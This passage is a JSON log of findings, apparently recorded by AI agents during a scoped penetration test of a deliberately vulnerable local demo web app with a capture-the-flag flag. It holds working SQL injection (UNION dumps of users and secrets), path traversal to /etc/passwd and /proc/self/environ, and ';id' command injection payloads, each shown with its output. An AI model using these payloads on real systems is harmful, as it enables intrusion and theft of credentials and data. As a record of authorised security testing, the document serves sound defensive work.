@@ -1,0 +1,1326 @@
+[
+	{
+		"id": "fct_e75f5032",
+		"summary": "Round-2 RoE compliance: 6 non-persistent POST /login, 0 POST /comment, 0 writes; read-only GETs only",
+		"detail": "Requests issued in round 2 to the single in-scope asset http://127.0.0.1:18080: 5 GET /healthz (reachability probes, incl. one standalone probe run) + 6 non-persistent POST /login (5 SQLi cases in fnd_b72f64c8 + exactly 1 admin/admin for fnd_5bc79984) + 3 GET /download (1 path-disclosure probe + /tmp/flag.txt + /proc/self/environ) + 1 GET /search (UNION secrets). Total 15 requests. Zero POST /comment; zero data writes / state changes; no brute-force; no DoS; no other host or port contacted. POST bodies were limited to the documented /login auth checks; the only credential pair used outside the injection probes was the source-disclosed admin/admin (single request).",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "Test runs (all exit 0): go -C ./work/repro-2 test -v -count=1 ./probe/ (1 GET /healthz); ./findings/fnd_b72f64c8/ (1 GET /healthz + 5 POST /login); ./findings/fnd_5bc79984/ (1 GET /healthz + 1 POST /login admin/admin); ./findings/fnd_73041ca3/ (1 GET /healthz + 1 GET /download); ./findings/flag_capture/ (1 GET /healthz + 2 GET /download + 1 GET /search). No POST /comment request appears in any run.",
+		"finding_ids": [
+			"fnd_b72f64c8",
+			"fnd_5bc79984",
+			"fnd_73041ca3",
+			"fnd_269dca93",
+			"fnd_0240baab"
+		],
+		"tags": [
+			"round-2",
+			"roe",
+			"constraint"
+		],
+		"source": "Mira Proofeix",
+		"created_at": "2026-12-14 20:15:40",
+		"updated_at": "2026-12-14 20:15:40",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_623be0a0",
+		"summary": "Round-2 independent capture: DEMO_FLAG=EXOCOMP{webapp_path_traversal} read unauthenticated via three read-only channels",
+		"detail": "Expected/observed value: EXOCOMP{webapp_path_traversal}. Indepenently captured in round 2 via three read-only GET channels against the single in-scope asset http://127.0.0.1:18080: (a) GET /download?file=/tmp/flag.txt -\u003e HTTP 200, body \"EXOCOMP{webapp_path_traversal}\\n\"; (b) GET /download?file=/proc/self/environ -\u003e HTTP 200, body contains \"DEMO_FLAG=EXOCOMP{webapp_path_traversal}\" (also container=podman, HOSTNAME=exocomp-demo-vulnerable-webapp, PYTHON_VERSION=3.12.13); (c) GET /search?q=' AND 1=0 UNION SELECT id, '[secrets]', flag FROM secrets --  -\u003e HTTP 200, rendered \"#1 [secrets]: EXOCOMP{webapp_path_traversal}\". No writes, no brute-force, no DoS; no table other than secrets queried for channel (c). Go PoC under ./work/repro-2/findings/flag_capture/ passed (exit 0).",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "$ go -C ./work/repro-2 test -v -count=1 ./findings/flag_capture/\n--- PASS: TestCaptureDemoFlag (0.00s)\n(a) GET /download?file=/tmp/flag.txt -\u003e 200 \"EXOCOMP{webapp_path_traversal}\\n\"\n(b) GET /download?file=/proc/self/environ -\u003e 200 contains \"DEMO_FLAG=EXOCOMP{webapp_path_traversal}\"\n(c) GET /search?q=' AND 1=0 UNION SELECT id, '[secrets]', flag FROM secrets -- -\u003e 200 \"#1 [secrets]: EXOCOMP{webapp_path_traversal}\"",
+		"asset_ids": [
+			"ast_b382103e",
+			"ast_6f1c8a56"
+		],
+		"finding_ids": [
+			"fnd_269dca93",
+			"fnd_0240baab"
+		],
+		"tags": [
+			"round-2",
+			"demo_flag",
+			"flag",
+			"impact"
+		],
+		"source": "Mira Proofeix",
+		"created_at": "2026-12-14 20:15:38",
+		"updated_at": "2026-12-14 20:15:38",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_6675d24a",
+		"summary": "fnd_e3a972cf (stored XSS via /comment body) remains candidate/unverified - writes prohibited, no POST /comment issued",
+		"detail": "Round-2 could not dynamically verify fnd_e3a972cf because the human explicitly declined all data writes to the target. No POST /comment was issued (0 writes). Basis remains source review + observed rendering context only: handle_index() escapes author but emits body raw, f\\\"\u003cli\u003e\u003cstrong\u003e{html.escape(row['author'])}\u003c/strong\u003e: {row['body']}\u003c/li\u003e\\\", inside a text/html page; GET / confirms the comments \u003cul\u003e rendering context. Confirmation requires a separate explicit write authorization for a single POST /comment payload then GET / to observe the unescaped marker. Finding left as candidate/unverified.",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "Source /app/server.py handle_index(): f\"\u003cli\u003e\u003cstrong\u003e{html.escape(row['author'])}\u003c/strong\u003e: {row['body']}\u003c/li\u003e\" - author escaped, body raw; /comment performs a parameterised INSERT of body verbatim.",
+		"finding_ids": [
+			"fnd_e3a972cf"
+		],
+		"tags": [
+			"round-2",
+			"xss",
+			"limitation",
+			"candidate"
+		],
+		"source": "Mira Proofeix",
+		"created_at": "2026-12-14 20:15:38",
+		"updated_at": "2026-12-14 20:15:38",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_cc708033",
+		"summary": "Untested DoS hypothesis: read_form() trusts Content-Length without an upper bound (handler.rfile.read(length))",
+		"detail": "Source /app/server.py read_form(): 'length = int(handler.headers.get(\"Content-Length\", \"0\") or \"0\"); raw = handler.rfile.read(length)' - no maximum body size is enforced before reading the body into memory. A very large Content-Length could cause memory exhaustion / a DoS condition. This was NOT TESTED during round 2: DoS testing is explicitly prohibited by the rules of engagement. Recorded as an untested hypothesis for completeness; it is not a verified finding.",
+		"kind": "hypothesis",
+		"confidence": "unverified",
+		"evidence": "length = int(handler.headers.get(\"Content-Length\", \"0\") or \"0\"); raw = handler.rfile.read(length).decode(\"utf-8\", errors=\"replace\")",
+		"tags": [
+			"round-2",
+			"dos",
+			"untested",
+			"hypothesis"
+		],
+		"source": "Mira Proofeix",
+		"created_at": "2026-12-14 20:15:38",
+		"updated_at": "2026-12-14 20:15:38",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_d0fb6934",
+		"summary": "Round-2 reproduction confirms SQLite backend (SQLite 'unrecognized token' error; group_concat()/UNION SELECT work)",
+		"detail": "Round-2 reproduction dynamically confirms the inferred SQLite backend: POST /login with username=\"admin'\" returns HTTP 500 'SQL error: unrecognized token: \"x'\"' (SQLite wording), and UNION SELECT with SQLite group_concat(username||':'||password||':'||role) FROM users succeeded on /login; /search UNION SELECT id,'[secrets]',flag FROM secrets also succeeded. This corroborates asset ast_0f9c182f ('SQLite (inferred)').",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "POST /login username=\"admin'\" -\u003e 500 'SQL error: unrecognized token: \"x'\"'; UNION SELECT group_concat(...) FROM users -\u003e 200 'Welcome, admin:admin:admin,alice:wonderland:user (x).'",
+		"asset_ids": [
+			"ast_0f9c182f",
+			"ast_6f1c8a56"
+		],
+		"finding_ids": [
+			"fnd_b72f64c8",
+			"fnd_0240baab"
+		],
+		"tags": [
+			"round-2",
+			"sqlite",
+			"confirmed"
+		],
+		"source": "Mira Proofeix",
+		"created_at": "2026-12-14 20:15:38",
+		"updated_at": "2026-12-14 20:15:38",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_26450d56",
+		"summary": "Executed evidence for fnd_73041ca3 (absolute path disclosure) captured as a by-product; no verdict claimed by reproducer",
+		"detail": "Incidental executed evidence captured by the reproducer while running the path-traversal negative control (fnd_269dca93). This observation is offered to whoever verifies fnd_73041ca3; the reproducer did NOT claim a verdict on it because it was not part of the assigned candidate set. Test: GET /download?file=exocomp-does-not-exist.txt over plain HTTP returns HTTP 404 with body \"Cannot read exocomp-does-not-exist.txt: [Errno 2] No such file or directory: '/app/files/exocomp-does-not-exist.txt'\", disclosing both the absolute deployment directory /app/files and that the service runs in a Python (Errno 2) environment. Reproducible with: go -C ./work/repro-1 test -v -count=1 ./findings/fnd_269dca93/...",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "GET /download?file=exocomp-does-not-exist.txt -\u003e 404, 117 bytes\n\"Cannot read exocomp-does-not-exist.txt: [Errno 2] No such file or directory: '/app/files/exocomp-does-not-exist.txt'\"\nCaptured in ./work/repro-1/evidence/fnd_269dca93_download_path_traversal.txt (section \"3) negative control\")",
+		"asset_ids": [
+			"ast_b382103e"
+		],
+		"finding_ids": [
+			"fnd_73041ca3",
+			"fnd_269dca93"
+		],
+		"tags": [
+			"information-disclosure",
+			"out-of-assignment",
+			"evidence"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:25",
+		"updated_at": "2026-12-14 20:12:25",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_8914155b",
+		"summary": "No TLS listener: TLS handshake fails with \"first record does not look like a TLS handshake\"",
+		"detail": "tls.DialWithDialer(\"tcp\", \"127.0.0.1:18080\", InsecureSkipVerify=true, TLS\u003e=1.2) fails with: \"tls: first record does not look like a TLS handshake\" - the port speaks plaintext HTTP only, so there is no HTTPS endpoint to redirect to and HSTS cannot apply. The index page is delivered over http with \u003cform method=\"post\" action=\"/login\"\u003e containing \u003cinput name=\"password\" type=\"password\"\u003e, and a plaintext POST /login with empty credentials is answered 200 \"\u003cp\u003eInvalid credentials.\u003c/p\u003e\" with no Set-Cookie and no Location redirect; Strict-Transport-Security is absent everywhere. Limitation: the listener is bound to 127.0.0.1 only, so an on-path attacker must already be on the host - credential interception was not demonstrated.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "TLS dial error: tls: first record does not look like a TLS handshake\nPOST /login body=\"username=\u0026password=[REDACTED] over plain HTTP -\u003e 200 \"\u003cp\u003eInvalid credentials.\u003c/p\u003e\", no Set-Cookie\nServer: exocomp-demo-webapp/1.0 Python/3.12.13",
+		"finding_ids": [
+			"fnd_35d21755"
+		],
+		"tags": [
+			"tls",
+			"cleartext",
+			"verified",
+			"limitation"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:16",
+		"updated_at": "2026-12-14 20:12:16",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_d488c95c",
+		"summary": "Reproduction deliverables and re-run instructions under ./work/repro-1",
+		"detail": "Reproduction deliverables written under ./work/repro-1/ (relative to the sandbox root): go.mod, internal/repro/{repro.go,raw.go} (shared helpers), findings/\u003cfinding-id\u003e/\u003cslug\u003e_test.go (one runnable Go test per candidate), evidence/*.txt (captured HTTP exchanges). Re-run with: REPRO_TARGET_URL=http://127.0.0.1:18080 go -C ./work/repro-1 test -v -count=1 ./findings/fnd_1daed55f/... (per finding) or ./findings/... (all). Optional REPRO_EVIDENCE_DIR overrides where artefacts are written (default ../../evidence relative to the test package). If the target is unreachable the tests call t.Skipf and never fail spuriously; the target URL is only ever read from the environment with the documented in-scope default, no credentials or secrets are embedded.",
+		"kind": "tooling",
+		"confidence": "observed",
+		"evidence": "$ go -C ./work/repro-1 test -v -count=1 ./findings/fnd_1daed55f/...\n=== RUN TestOSCommandInjectionViaPingHost ... --- PASS: TestOSCommandInjectionViaPingHost (1.06s)\nok exocomp-repro/findings/fnd_1daed55f 0.012s",
+		"tags": [
+			"reproduction",
+			"deliverable",
+			"go-test"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:16",
+		"updated_at": "2026-12-14 20:12:16",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_377e0d1b",
+		"summary": "Stored XSS hypothesis fct_03abfff1 was NOT tested by the reproducer (no POST /comment) and stays unverified",
+		"detail": "The human declined any data writes to the target, so the reproducer did NOT submit any POST /comment and did not test stored XSS. fct_03abfff1 therefore remains an untested hypothesis with no executed evidence, and no verdict was recorded on it. Note that the verified command injection (fnd_1daed55f), path traversal (fnd_269dca93) and SQL injection (fnd_0240baab) already demonstrate a strictly stronger impact than stored XSS, so the missing stored-XSS proof does not change the overall risk picture.",
+		"kind": "observation",
+		"confidence": "unverified",
+		"evidence": "RoE: \"DO NOT POST to /comment and do not perform any other state-changing write.\" Reproduction suite contains no POST to /comment; the only POSTs are empty-credential POST /login calls.",
+		"finding_ids": [
+			"fnd_1a794aa0"
+		],
+		"tags": [
+			"roe",
+			"stored-xss",
+			"not-tested",
+			"limitation"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:12",
+		"updated_at": "2026-12-14 20:12:12",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_c0301350",
+		"summary": "RoE compliance during reproduction: exactly 2 non-persistent empty-credential POST /login, zero POST /comment, zero data writes",
+		"detail": "Across the whole reproduction suite (10 test packages, several runs) only two state-affecting-looking requests were issued: both were POST /login with an EMPTY username and EMPTY password (non-persistent auth checks returning \"\u003cp\u003eInvalid credentials.\u003c/p\u003e\" with no cookie and no redirect). POST /comment was never called, no comment/note was created or modified, no file was written on the target, and no credentials were guessed. The reproduction payloads were limited to benign commands (echo, id, uname -s), read-only file reads (welcome.txt, /etc/passwd) and read-only SQL expressions (boolean pair + one UNION SELECT of a literal).",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "POST /login body=\"username=\u0026password=[REDACTED] -\u003e 200, no Set-Cookie (issued twice, once in fnd_35d21755 and once in fnd_1a794aa0)\nNo POST /comment request was ever sent; fnd_1a794aa0 test asserts GET /comment -\u003e 404 only.",
+		"finding_ids": [
+			"fnd_35d21755",
+			"fnd_1a794aa0"
+		],
+		"tags": [
+			"roe",
+			"non-destructive",
+			"limitation"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:12",
+		"updated_at": "2026-12-14 20:12:12",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_96442c2c",
+		"summary": "CSRF impact NOT demonstrable: app issues no session cookie, so no ambient authority to abuse",
+		"detail": "Counterevidence recorded on the verified CSRF finding fnd_1a794aa0: the absence of controls is confirmed (both POST forms carry no hidden input and no csrf/xsrf/token/nonce field; GET /comment and GET /login return 404 so there is no token-issuing GET step; zero Set-Cookie headers on every response including the empty-credential POST /login), but because the application is stateless and issues no session credential, the classic CSRF impact (forcing a victim's browser to act with the victim's ambient authenticated state) cannot be demonstrated. No cross-site request was forged. This is a defence-in-depth/hygiene gap with unproven exploitability; severity stays low.",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "form 1: action=/comment fields=author,body token_fields=[] has_hidden_input=false\nform 2: action=/login fields=username,password token_fields=[] has_hidden_input=false\nGET /comment -\u003e 404, GET /login -\u003e 404\nPOST /login (empty creds) -\u003e 200 \"\u003cp\u003eInvalid credentials.\u003c/p\u003e\", no Set-Cookie, no Location",
+		"finding_ids": [
+			"fnd_1a794aa0"
+		],
+		"tags": [
+			"csrf",
+			"counterevidence",
+			"verified"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:09",
+		"updated_at": "2026-12-14 20:12:09",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_ccd959b0",
+		"summary": "SQLi in /search?q= confirmed by error-based, boolean and UNION probes (3 columns: id,title,body)",
+		"detail": "Beyond the error-based probe, minimal non-destructive SQL injection proof: the search result list renders three columns (id, title, body). GET /search?q=Welcome -\u003e 1 row; q=' OR '1'='1 -\u003e 2 rows (rows #1 Welcome and #2 TODO: Find the hidden flag); q=x' AND '1'='2 -\u003e 0 rows; q=' UNION SELECT 999,'exocomp-union-proof','z'-- -\u003e row \"#999 \u003cstrong\u003eexocomp-union-proof\u003c/strong\u003e: z\" is rendered although id 999 does not exist in the database. Reflection control: q=exocomp-union-proof returns 0 rows, i.e. q is NOT reflected into the HTML, so the marker can only have come from the SQL result set. Only the two pre-existing demo notes plus the single injected probe row were displayed - the database was not dumped.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "GET /search?q=' -\u003e 500 \"SQL error: unrecognized token: \\\"'\\\"\"\nGET /search?q=Welcome -\u003e 200, 1 row\nGET /search?q=' OR '1'='1 -\u003e 200, 2 rows\nGET /search?q=x' AND '1'='2 -\u003e 200, 0 rows\nGET /search?q=' UNION SELECT 999,'exocomp-union-proof','z'-- -\u003e 200, 3 rows incl. #999 \u003cstrong\u003eexocomp-union-proof\u003c/strong\u003e\nGET /search?q=exocomp-union-proof -\u003e 200, 0 rows (no reflection)",
+		"asset_ids": [
+			"ast_6f1c8a56"
+		],
+		"finding_ids": [
+			"fnd_0240baab"
+		],
+		"tags": [
+			"sqli",
+			"verified",
+			"minimal-poc"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:09",
+		"updated_at": "2026-12-14 20:12:09",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_3d54a552",
+		"summary": "/download negative control confirms real file resolution and leaks base dir /app/files",
+		"detail": "Negative control for the path-traversal reproduction: GET /download?file=exocomp-does-not-exist.txt returns 404 whose body is \"Cannot read exocomp-does-not-exist.txt: [Errno 2] No such file or directory: '/app/files/exocomp-does-not-exist.txt'\". This proves the handler resolves names against /app/files on disk (so the 839-byte /etc/passwd response is a genuine traversal, not a canned body) and it additionally discloses the application's absolute base directory /app/files as an error-message information leak. Traversal payload GET /download?file=../../../../etc/passwd returned 200, application/octet-stream, 839 bytes.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "GET /download?file=exocomp-does-not-exist.txt -\u003e 404 \"Cannot read exocomp-does-not-exist.txt: [Errno 2] No such file or directory: '/app/files/exocomp-does-not-exist.txt'\"\nGET /download?file=../../../../etc/passwd -\u003e 200, 839 bytes, root:x:0:0:root:/root:/bin/bash ...\nGET /download?file=welcome.txt -\u003e 200, 48 bytes",
+		"asset_ids": [
+			"ast_b382103e"
+		],
+		"finding_ids": [
+			"fnd_269dca93"
+		],
+		"tags": [
+			"path-traversal",
+			"information-disclosure",
+			"verified"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:06",
+		"updated_at": "2026-12-14 20:12:06",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_60cc0732",
+		"summary": "/ping?host= command injection confirmed non-reflectively: ;id runs as nobody (uid 65534)",
+		"detail": "Non-reflective proof of OS command execution beyond the scanner's echo probe: GET /ping?host=127.0.0.1%3Bid returns body \"127.0.0.1\\nuid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)\\n\" (69 bytes, HTTP 200) and GET /ping?host=127.0.0.1%3Buname%20-s returns \"127.0.0.1\\nLinux\\n\". Neither \"uid=\" nor \"Linux\" appears in the request text, so the output can only come from an executed command. Baseline host=127.0.0.1 returns only \"127.0.0.1\\n\" (10 bytes). The webapp service therefore runs as nobody (uid 65534); injected commands execute with that (unprivileged) account.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "GET /ping?host=127.0.0.1%3Bid -\u003e 200 \"127.0.0.1\\nuid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)\\n\"\nGET /ping?host=127.0.0.1%3Buname%20-s -\u003e 200 \"127.0.0.1\\nLinux\\n\"\nGET /ping?host=127.0.0.1 -\u003e 200 \"127.0.0.1\\n\"",
+		"asset_ids": [
+			"ast_21a41152"
+		],
+		"finding_ids": [
+			"fnd_1daed55f"
+		],
+		"tags": [
+			"rce",
+			"verified",
+			"reproduction"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:06",
+		"updated_at": "2026-12-14 20:12:06",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_06716668",
+		"summary": "No container images available; Go reproduction tests ran directly on the sandbox host",
+		"detail": "containers.Images returned \"0 images available\", so no lab container could be created for the reproduction. Instead the Go 1.27.4 toolchain was executed directly on the sandbox host (programs.Execute with the bundled \"go\"), which reaches 127.0.0.1:18080 on loopback. The sandbox root resolves to /tmp/mydemo-flash/work/repro-1, so the deliverables are ./work/repro-1/findings/\u003cfinding-id\u003e/*_test.go and ./work/repro-1/evidence/*.txt relative to the sandbox root.",
+		"kind": "tooling",
+		"confidence": "observed",
+		"evidence": "containers.Images -\u003e \"0 images available\"\n$ go version -\u003e go version go1.27.4-X:nodwarf5 linux/amd64\n$ go -C ./work/repro-1 test -v -count=1 ./probe/... -\u003e dial ok, GET / status=200 OK server=\"exocomp-demo-webapp/1.0 Python/3.12.13\"",
+		"tags": [
+			"tooling",
+			"limitation",
+			"go-test"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:03",
+		"updated_at": "2026-12-14 20:12:03",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_17506e24",
+		"summary": "Independent reproduction suite confirms 7/10 candidates and refutes 3 nuclei info findings",
+		"detail": "All 7 security-relevant candidate findings (command injection, path traversal, SQLi, cleartext/no-TLS, anti-CSRF token + session-cookie absence, missing security headers, Python version disclosure) were reproduced with executable Go tests and then verified via findings.Verify. The 3 nuclei info-level entries (fnd_06406b81, fnd_4596e0e1, fnd_acd439fc) were re-checked: the scanner observations reproduce accurately, but none is a vulnerability, so all three were moved to false_positive with counterevidence.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "$ go -C ./work/repro-1 test -v -count=1 -timeout 300s ./findings/...\nok  exocomp-repro/findings/fnd_0240baab 0.006s\nok  exocomp-repro/findings/fnd_06406b81 0.004s\nok  exocomp-repro/findings/fnd_0daf548e 0.008s\nok  exocomp-repro/findings/fnd_1a794aa0 0.006s\nok  exocomp-repro/findings/fnd_1daed55f 0.012s\nok  exocomp-repro/findings/fnd_269dca93 0.005s\nok  exocomp-repro/findings/fnd_35d21755 0.004s\nok  exocomp-repro/findings/fnd_4596e0e1 0.003s\nok  exocomp-repro/findings/fnd_acd439fc 0.004s\nok  exocomp-repro/findings/fnd_cc5b1b7c 0.008s\n(all packages exit code 0)",
+		"asset_ids": [
+			"ast_6925081f"
+		],
+		"finding_ids": [
+			"fnd_1daed55f",
+			"fnd_269dca93",
+			"fnd_0240baab",
+			"fnd_35d21755",
+			"fnd_1a794aa0",
+			"fnd_cc5b1b7c",
+			"fnd_0daf548e",
+			"fnd_06406b81",
+			"fnd_4596e0e1",
+			"fnd_acd439fc"
+		],
+		"tags": [
+			"reproduction",
+			"go-test",
+			"verification"
+		],
+		"source": "Nikola Proofix",
+		"created_at": "2026-12-14 20:12:03",
+		"updated_at": "2026-12-14 20:12:03",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_fc9084ba",
+		"summary": "vulnx CVE mapping found no applicable CVE: the app uses CPython 3.12 stdlib only and all defects are application-level code flaws.",
+		"detail": "vulnx v2.0.2 queries run: `-p cpython -s critical,high` -\u003e 0 results; keyword \"http.server\" -\u003e only CVE-2021-2135 and CVE-2020-14644 (Oracle WebLogic Server, irrelevant); `-p python` top hits are all Pillow advisories (not installed); `-p sqlite` critical/high hits are buffer overflow / command injection requiring a crafted DB file. The disclosed source imports only Python standard library modules, so there is no third-party dependency surface. Result written to ./work/disc2-web/scans/disc2-vulnx-cve-mapping.md.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "vulnx search --json --limit 8 \"http.server\" -\u003e results: CVE-2021-2135 Oracle WebLogic Server RCE, CVE-2020-14644 Oracle WebLogic Server RCE\nvulnx search --silent --json --limit 10 -p python -\u003e total 324, top 10 all \"Pillow - ...\"\nvulnx search --silent --json --limit 5 -p cpython -s critical,high -\u003e empty output (0 results)",
+		"tags": [
+			"vulnx",
+			"cve",
+			"no-cve"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:11:24",
+		"updated_at": "2026-12-14 20:11:24",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_cbe32fed",
+		"summary": "ffuf could not be executed in this sandbox (exits with an error and no output); path enumeration was done with curl instead.",
+		"detail": "ffuf failed twice via programs.Execute with no stdout/stderr returned (both \"-o ./work/...\" and \"-o work/...\" variants), while curl with the same relative output paths worked. Endpoint enumeration was therefore done with a single multi-URL curl invocation instead. No conclusion about the target was drawn from the ffuf failure.",
+		"kind": "tooling",
+		"confidence": "observed",
+		"evidence": "programs.Execute ffuf dir -u http://127.0.0.1:18080/FUZZ -w work/disc2-web/wordlist-endpoints.txt ... -\u003e Program \"ffuf\" exited with an error (no output). Fallback: curl with 8 URLs -\u003e all 404 \"not found\".",
+		"tags": [
+			"tooling",
+			"ffuf"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:27",
+		"updated_at": "2026-12-14 20:10:27",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_4180647d",
+		"summary": "/login returns HTML with Content-Type: text/plain (MIME mismatch); / and /search return text/html.",
+		"detail": "handle_login() and handle_index() call send_text() without a content_type argument, so the default \"text/plain; charset=utf-8\" is used for HTML bodies on /login (and text/html is only set explicitly on / and /search). Documented for the stored-XSS finding: /login is not an HTML rendering context, /search is.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "POST /login -\u003e Content-Type: text/plain; charset=utf-8 with \u003c!doctype html\u003e body\nGET /search?q=no_such_note -\u003e Content-Type: text/html; charset=utf-8",
+		"asset_ids": [
+			"ast_c93d7c04"
+		],
+		"tags": [
+			"mime",
+			"content-type"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:24",
+		"updated_at": "2026-12-14 20:10:24",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_df1262db",
+		"summary": "No data writes were performed on the target, so the stored XSS candidate is source-evidence only; no brute-force credential testing was done.",
+		"detail": "Per the human's decision, zero POST requests were sent to /comment and no other state-changing request was issued. Stored XSS is therefore supported by source-code evidence only (body emitted unescaped by handle_index()) and must be validated by the reproducer with an explicitly authorized write. Credential guessing was also avoided: the only password tried was admin/admin, taken verbatim from the disclosed source (one request).",
+		"kind": "constraint",
+		"confidence": "observed",
+		"evidence": "No POST /comment issued. Requests issued were GET on /, /healthz, /search, /download, /ping, /login (404), /comment (404), /admin etc., plus POST /login with 6 payloads total.",
+		"tags": [
+			"roe",
+			"limitation",
+			"no-write"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:24",
+		"updated_at": "2026-12-14 20:10:24",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_0135612e",
+		"summary": "/download error messages disclose the resolved absolute filesystem path, leaking the deployment root /app/files.",
+		"detail": "handle_download() returns \"Cannot read {name}: {error}\" where {error} is the raw OSError including the fully resolved absolute path '/app/files/../../nonexistent-probe-xyz.txt'. This leaks the application deployment root and confirms FILES_DIR without needing the source disclosure. Recorded as a low candidate finding.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -sS -i 'http://127.0.0.1:18080/download?file=..%2F..%2Fnonexistent-probe-xyz.txt'\n-\u003e HTTP/1.0 404 Not Found\n   Cannot read ../../nonexistent-probe-xyz.txt: [Errno 2] No such file or directory: '/app/files/../../nonexistent-probe-xyz.txt'",
+		"asset_ids": [
+			"ast_568923b8"
+		],
+		"tags": [
+			"info-disclosure",
+			"error-handling"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:22",
+		"updated_at": "2026-12-14 20:10:22",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_9570196a",
+		"summary": "/healthz is unauthenticated but discloses only \"ok\" - no sensitive information, no finding.",
+		"detail": "GET /healthz returns 200 with body \"ok\\n\" and no version, dependency or metric data. Unauthenticated liveness endpoints are expected to be public, so no finding is raised. No sensitive diagnostics are exposed through it.",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "curl -sS -i http://127.0.0.1:18080/healthz -\u003e HTTP/1.0 200 OK, Content-Type: text/plain; charset=utf-8, Content-Length: 3, body \"ok\"",
+		"asset_ids": [
+			"ast_a47dac8a"
+		],
+		"tags": [
+			"healthz",
+			"negative-result"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:22",
+		"updated_at": "2026-12-14 20:10:22",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_aa629bfd",
+		"summary": "No hidden or undocumented endpoints exist; the full attack surface is the 7 routes present in the disclosed source.",
+		"detail": "do_GET routes only /healthz, /, /search, /download, /ping; do_POST routes only /login, /comment. Confirmed live: /admin /flag /robots.txt /server.py /config /debug /notes /.env all return 404 \"not found\". Static source file is not served directly (must go through /download traversal).",
+		"kind": "negative",
+		"confidence": "observed",
+		"evidence": "curl multiple URLs /admin /flag /robots.txt /server.py /config /debug /notes /.env -\u003e all \"not found\" (HTTP 404)",
+		"asset_ids": [
+			"ast_3dc3a850"
+		],
+		"tags": [
+			"enumeration",
+			"negative-result"
+		],
+		"source": "Anya Scansen",
+		"created_at": "2026-12-14 20:10:19",
+		"updated_at": "2026-12-14 20:10:19",
+		"confirmed_at": "0001-01-01 00:00:00"
+	},
+	{
+		"id": "fct_dcd68848",
+		"summary": "Only GET and POST are implemented; OPTIONS/TRACE/HEAD return 501 from the stdlib handler, GET /login and GET /comment return 404.",
+		"detail": "BaseHTTPRequestHandler without do_OPTIONS/do_TRACE/do_HEAD responds 501 \"Unsupported method\" with a stdlib HTML error page including the Python version banner. do_POST on an unhandled path (/search) returns 404 \"not found\". No state-changing GET route exists, which is why the no-write rule was enforceable during testing.",
+		"kind": "observation",
+		"confidence": "observed",
+		"evidence": "curl -X OPTIONS http://127.0.0.1:18080/ -\u003e HTTP/1.0 501 Unsupported method ('OPTIONS') + stdlib Error response HTML\ncurl -X TRACE   http://127.0.0.1:18080/ -\u003e HTTP/1.0 501 Unsupported method ('TRACE')\ncurl -X POST /search -\u003e HTTP/1.0 404 Not Found \"not found\"\ncurl /login (GET) -\u003e 404;  curl /comment (GET) -\u003e 404",
+		"asset_ids": [
+			"ast_3dc3a850"
